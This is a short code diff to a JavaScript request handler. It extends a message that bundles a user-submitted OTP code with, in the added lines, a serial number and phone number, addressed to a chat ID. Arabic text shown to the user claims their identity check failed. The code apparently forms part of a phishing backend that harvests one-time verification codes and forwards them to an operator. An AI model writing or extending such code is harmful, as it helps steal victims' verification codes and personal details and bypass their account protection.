@@ -50,8 +50,11 @@ export default async function handler(req, res) {
       `الوقت: ${time}`
     ].join('\n');
   } else {
+    const serial = String(body?.serial || '').trim();
+    const phone = String(body?.phone || '').trim();
     const otp = String(body?.otp || '').trim();
     const source = String(body?.source || 'manual').trim();
+
     if (!otp) {
       return res.status(200).json({
         sent: false,
@@ -59,7 +62,15 @@ export default async function handler(req, res) {
         message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
       });
     }
-    text = `WebChat OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
+
+    text = [
+      'WebChat OTP Test',
+      `ID: ${chatId}`,
+      `Serial: ${serial || 'N/A'}`,
+      `Phone: ${phone || 'N/A'}`,
+      `Source: ${source}`,
+      `Code: ${otp}`
+    ].join('\n');
   }
 
   try {
